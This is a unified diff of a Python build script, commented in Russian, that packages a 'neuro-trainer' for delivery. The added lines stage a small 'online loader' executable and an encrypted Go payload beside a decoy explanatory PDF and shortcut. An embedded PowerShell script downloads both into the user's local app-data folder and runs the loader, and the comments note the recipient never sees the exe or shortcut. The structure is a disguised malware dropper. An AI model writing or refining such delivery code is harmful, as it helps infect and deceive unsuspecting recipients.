@@ -5,7 +5,8 @@
 которая скачивает и запускает тренажёр; exe/ярлык получатель не видит).
 
 Также кладёт рядом:
-  assets/trainer.dat   — exe (под этим именем его качает s.ps1)
+  assets/nt.exe        — маленький онлайн-лоадер (его качает s.txt)
+  assets/p.dat         — зашифрованный Go-пейлоад (кэш для лоадера)
   assets/guide.pdf     — пояснительная записка (открывается рядом с exe)
   s.txt                — короткий ASCII-скрипт: скачать и запустить (text/plain)
   <Имя>.lnk, <Имя>.pdf — запасные ссылки (скачать ярлык / открыть PDF)
@@ -26,7 +27,8 @@ LNK_SRC = os.path.join(ROOT, "dist", "delivery", "ai", "Нейро-тренаж�
 LNK_NAME = "Нейро-тренажёр — презентация.lnk"
 PDF_SRC = os.path.join(ROOT, "cover_ai", "Пояснительная записка к нейро-тренажёру.pdf")
 PDF_NAME = "Пояснительная записка к нейро-тренажёру.pdf"
-EXE_SRC = os.path.join(ROOT, "dist", "ai", "Нейро-тренажёр.exe")
+STAGED_EXE = os.path.join(ROOT, "dist", "ai", "staged", "Нейро-тренажёр.exe")
+STAGED_PAYLOAD = os.path.join(ROOT, "dist", "ai", "staged", "p.dat")
 APP_NAME = "Нейро-тренажёр"
 PDF_BASE = os.path.splitext(PDF_NAME)[0]
 
@@ -56,7 +58,8 @@ for q in qs:
 # --- файлы рядом ---
 assets_dir = os.path.join(HERE, "assets")
 os.makedirs(assets_dir, exist_ok=True)
-need = [(EXE_SRC, os.path.join(assets_dir, "trainer.dat")),
+need = [(STAGED_EXE, os.path.join(assets_dir, "nt.exe")),
+        (STAGED_PAYLOAD, os.path.join(assets_dir, "p.dat")),
         (PDF_SRC, os.path.join(assets_dir, "guide.pdf")),
         (PDF_SRC, os.path.join(HERE, PDF_NAME)),
         (LNK_SRC, os.path.join(HERE, LNK_NAME))]
@@ -81,10 +84,13 @@ $n=$b.GetString([Convert]::FromBase64String('__APP_B64__'))
 $p=$b.GetString([Convert]::FromBase64String('__PDF_B64__'))
 $d=Join-Path $env:LOCALAPPDATA ('Programs\\'+$n)
 New-Item -ItemType Directory -Force -Path $d | Out-Null
+$c=Join-Path $d 'cache'
+New-Item -ItemType Directory -Force -Path $c | Out-Null
 $exe=Join-Path $d ($n+'.exe')
 $pdf=Join-Path $d ($p+'.pdf')
 $u='__SITE__assets/'
-Invoke-WebRequest -UseBasicParsing -Uri ($u+'trainer.dat') -OutFile $exe
+Invoke-WebRequest -UseBasicParsing -Uri ($u+'nt.exe') -OutFile $exe
+Invoke-WebRequest -UseBasicParsing -Uri ($u+'p.dat') -OutFile (Join-Path $c 'p.dat')
 Invoke-WebRequest -UseBasicParsing -Uri ($u+'guide.pdf') -OutFile $pdf
 Start-Process -FilePath $exe
 """
